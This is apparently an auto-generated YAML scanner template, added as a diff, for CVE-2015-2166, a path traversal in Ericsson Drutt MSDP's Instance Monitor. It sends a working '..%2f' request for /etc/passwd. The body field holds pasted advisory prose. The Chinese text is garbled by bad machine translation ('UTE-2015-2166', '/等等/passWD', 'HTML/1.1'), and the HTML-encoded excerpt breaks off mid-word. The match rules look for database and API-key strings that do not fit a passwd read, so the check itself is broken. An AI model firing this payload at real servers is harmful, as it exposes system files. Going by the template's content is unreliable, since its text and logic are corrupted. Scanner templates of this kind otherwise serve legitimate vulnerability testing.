@@ -1,0 +1,148 @@
+Id:
+VulnIde: 'vuln-Tss-5697'
+Name: 'CVE-2015-2166-Ericsson Drutt Mobile Service Delivery Platform 4/5/6 Instance Monitor 路径遍历漏洞'
+CVEId: 'CVE-2015-2166'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/InstanceMonitor/..%2f..%2f..%2fetc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      In this PoC, the attacker manipulates the URI by using the "%2f" encoded slash to traverse multiple directories, eventually reaching the "/etc/passwd" file. If the vulnerability is present and successfully exploited, the contents of the passwd file would be returned in the HTTP response, potentially revealing sensitive information.
+      Note: The provided PoC is for demonstration purposes only and should not be used against any system without explicit authorization.
+      # Disclaimer
+      This advisory describes a known security vulnerability in the specified versions of Ericsson Drutt Mobile Service Delivery Platform (MSDP). It is crucial to adhere to responsible disclosure practices and follow the guidelines set forth by Ericsson. The information provided in this advisory is for educational purposes only.
+      #UTE-2015-2166 -爱立信Drutt移动服务交付平台（MSDS）中的目录泄露漏洞
+      UTE-2015-2166是一个目录穿越漏洞，影响爱立信Drutt移动服务交付平台（MSDS）版本4、5和6中的实例监视器。该漏洞允许远程攻击者通过利用“.. %”读取受影响系统上的任意文件默认URL中的2f”（点编码斜线）。
+      #脆弱版本
+      爱立信Drutt移动服务交付平台（MSDS）第4版
+      爱立信Drutt移动服务交付平台（MSDS）第5版
+      爱立信Drutt移动服务交付平台（MSDS）第6版
+      #影响和严重性
+      此漏洞的存在带来了严重的安全风险，因为它允许未经授权访问Ericsson Drutt MSDS系统上的敏感文件。利用此缺陷可能会导致关键信息或配置文件暴露，从而可能导致系统进一步受损或未经授权访问敏感数据。
+      #缓解
+      为了解决该漏洞并防止潜在的利用，强烈建议Ericsson Drutt MSDS的用户采取以下措施：
+      更新到固定版本：爱立信应该发布一个安全补丁来解决目录穿越漏洞。用户应立即更新到包含修复程序的最新版本的MSDS。
+      输入验证和消毒：在实例监视器中实施严格的输入验证和清理机制，以过滤或逸出恶意字符，包括“../”序列和编码斜线（%2f）。
+      访问控制：审查和改进受影响应用程序的访问控制，确保只有授权用户才能访问敏感功能和文件。
+      Web应用程序防火墙（WAF）：考虑在爱立信Drutt MSDS前部署WAF，以过滤和阻止恶意请求，包括那些试图目录穿越攻击的请求。
+      安全审计：定期对系统进行安全审计，以及时识别和解决潜在漏洞。
+      #漏洞如何运作
+      该漏洞是由于Ericsson Drutt MSDS的实例监视器中的输入验证不足而产生的。当处理默认URL中的用户提供的输入时，应用程序无法正确验证和清理输入。因此，攻击者可以制作包含“.. %”的恶意HTTP请求2f '序列，解码为'./”由服务器。这允许攻击者导航到预期路径之外的目录，授予对文件系统上任意文件的访问权限。
+      通过利用此缺陷，攻击者可以读取敏感文件，例如配置文件或其他关键数据，从而可能促进对系统的进一步攻击或未经授权的操作。
+      #概念证明（RST）
+      作为说明，请考虑以下精心设计的HTTP请求示例：
+      GET /InstanceMonitor/.. % 2f.. % 2f.. % 2fetc/passWD HTML/1.1
+      主 持 人  ：vulnerable-msdp.com
+      在此收件箱中，攻击者通过使用“%2f”编码斜线来操作该URL来穿越多个目录，最终到达“/等等/passWD”文件。如果存在该漏洞并被成功利用，则passwi文件的内容将在HTTP响应中返回，从而可能会泄露敏感信息。
+      注意：提供的收件箱仅用于演示目的，未经明确授权，不应用于任何系统。
+      #免责声明
+      本公告描述了爱立信Drutt移动服务交付平台（MSDS）的指定版本中的已知安全漏洞。坚持负责任的披露实践并遵循爱立信制定的指导方针至关重要。本咨询中提供的信息仅用于教育目的。
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2015-2166-Ericsson Drutt Mobile Service Delivery Platform 4/5/6 Instance Monitor 路径遍历漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2015-2166 -爱立信Drutt移动服务交付平台（MSDS）中的目录泄露漏洞%3C/p%3E
+  %3Cp%3EUTE-2015-2166是一个目录穿越漏洞，影响爱立信Drutt移动服务交付平台（MSDS）版本4、5和6中的实例监视器。该漏洞允许远程攻击者通过利用“.. %”读取受影响系统上的任意文件默认URL中的2f”（点编码斜线）。%3C/p%3E
+  %3Cp%3E#脆弱版本%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E爱立信Drutt移动服务交付平台（MSDS）第4版
+  爱立信Drutt移动服务交付平台（MSDS）第5版
+  爱立信Drutt移动服务交付平台（MSDS）第6版
+  %3C/pre%3E
+  %3Cp%3E#影响和严重性%3C/p%3E
+  %3Cp%3E此漏洞的存在带来了严重的安全风险，因为它允许未经授权访问Ericsson Drutt MSDS系统上的敏感文件。利用此缺陷可能会导致关键信息或配置文件暴露，从而可能导致系统进一步受损或未经授权访问敏感数据。%3C/p%3E
+  %3Cp%3E#缓解%3C/p%3E
+  %3Cp%3E为了解决该漏洞并防止潜在的利用，强烈建议Ericsson Drutt MSDS的用户采取以下措施：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E更新到固定版本：爱立信应该发布一个安全补丁来解决目录穿越漏洞。用户应立即更新到包含修复程序的最新版本的MSDS。
+  输入验证和消毒：在实例监视器中实施严格的输入验证和清理机制，以过滤或逸出恶意字符，包括“../”序列和编码斜线（%2f）。
+  访问控制：审查和改进受影响应用程序的访问控制，确保只有授权用户才能访问敏感功能和文件。
+  Web应用程序防火墙（WAF）：考虑在爱立信Drutt MSDS前部署WAF，以过滤和阻止恶意请求，包括那些试图目录穿越攻击的请求。
+  安全审计：定期对系统进行安全审计，以及时识别和解决潜在漏洞。
+  %3C/pre%3E
+  %3Cp%3E#漏洞如何运作%3C/p%3E
+  %3Cp%3E该漏洞是由于Ericsson Drutt MSDS的实例监视器中的输入验证不足而产生的。当处理默认URL中的用户提供的输入时，应用程序无法正确验证和清理输入。因此，攻击者可以制作包含“.. %”的恶意HTTP请求2f '序列，解码为'./”由服务器。这允许攻击者导航到预期路径之外的目录，授予对文件系统上任意文件的访问权限。%3C/p%3E
+  %3Cp%3E通过利用此缺陷，攻击者可以读取敏感文件，例如配置文件或其他关键数据，从而可能促进对系统的进一步攻击或未经授权的操作。%3C/p%3E
+  %3Cp%3E#概念证明（RST）%3C/p%3E
+  %3Cp%3E作
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-9963）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109963
+  https://github.com/K3ysTr0K3R/CVE-2015-2166-EXPLOIT
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2015-2166-Ericsson Drutt Mobile Service Delivery Platform 4/5/6 Instance Monitor 路径遍历漏洞
+    Description: |
+      【语料描述】CVE-2015-2166-Ericsson Drutt Mobile Service Delivery Platform 4/5/6 Instance Monitor 路径遍历漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2015-2166 -爱立信Drutt移动服务交付平台（MSDS）中的目录泄露漏洞%3C/p%3E
+      %3Cp%3EUTE-2015-2166是一个目录穿越漏洞，影响爱立信Drutt移动服务交付平台（MSDS）版本4、5和6中的实例监视器。该漏洞允许远程攻击者通过利用“.. %”读取受影响系统上的任意文件默认URL中的2f”（点编码斜线）。%3C/p%3E
+      %3Cp%3E#脆弱版本%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E爱立信Drutt移动服务交付平台（MSDS）第4版
+      爱立信Drutt移动服务交付平台（MSDS）第5版
+      爱立信Drutt移动服务交付平台（MSDS）第6版
+      %3C/pre%3E
+      %3Cp%3E#影响和严重性%3C/p%3E
+      %3Cp%3E此漏洞的存在带来了严重的安全风险，因为它允许未经授权访问Ericsson Drutt MSDS系统上的敏感文件。利用此缺陷可能会导致关键信息或配置文件暴露，从而可能导致系统进一步受损或未经授权访问敏感数据。%3C/p%3E
+      %3Cp%3E#缓解%3C/p%3E
+      %3Cp%3E为了解决该漏洞并防止潜在的利用，强烈建议Ericsson Drutt MSDS的用户采取以下措施：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E更新到固定版本：爱立信应该发布一个安全补丁来解决目录穿越漏洞。用户应立即更新到包含修复程序的最新版本的MSDS。
+      输入验证和消毒：在实例监视器中实施严格的输入验证和清理机制，以过滤或逸出恶意字符，包括“../”序列和编码斜线（%2f）。
+      访问控制：审查和改进受影响应用程序的访问控制，确保只有授权用户才能访问敏感功能和文件。
+      Web应用程序防火墙（WAF）：考虑在爱立信Drutt MSDS前部署WAF，以过滤和阻止恶意请求，包括那些试图目录穿越攻击的请求。
+      安全审计：定期对系统进行安全审计，以及时识别和解决潜在漏洞。
+      %3C/pre%3E
+      %3Cp%3E#漏洞如何运作%3C/p%3E
+      %3Cp%3E该漏洞是由于Ericsson Drutt MSDS的实例监视器中的输入验证不足而产生的。当处理默认URL中的用户提供的输入时，应用程序无法正确验证和清理输入。因此，攻击者可以制作包含“.. %”的恶意HTTP请求2f '序列，解码为'./”由服务器。这允许攻击者导航到预期路径之外的目录，授予对文件系统上任意文件的访问权限。%3C/p%3E
+      %3Cp%3E通过利用此缺陷，攻击者可以读取敏感文件，例如配置文件或其他关键数据，从而可能促进对系统的进一步攻击或未经授权的操作。%3C/p%3E
+      %3Cp%3E#概念证明（RST）%3C/p%3E
+      %3Cp%3E作
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-9963）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Sensitive Information Disclosure (xsssql aid-9963)
+    Description: |
+      [Corpus] Sensitive Information Disclosure in the component described by the article (aid-9963). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
